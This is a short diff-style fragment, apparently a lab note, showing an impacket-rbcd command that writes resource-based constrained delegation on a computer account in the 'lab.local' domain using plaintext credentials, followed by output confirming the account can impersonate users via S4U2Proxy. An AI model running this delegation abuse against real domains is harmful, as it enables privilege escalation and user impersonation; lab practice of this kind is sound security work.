@@ -1,0 +1,10 @@
+Command:
+  impacket-rbcd -delegate-from 'delegator' -delegate-to 'WIN-GFUAGBTPP89$' \
+    -dc-ip 192.168.84.141 -action write 'lab.local/delegator:Password123'
+
+Result:
+  [*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty
+  [*] Delegation rights modified successfully!
+  [*] delegator can now impersonate users on WIN-GFUAGBTPP89$ via S4U2Proxy
+  [*] Accounts allowed to act on behalf of other identity:
+  [*]     delegator    (S-1-5-21-2189198132-521373945-2237657003-4198)
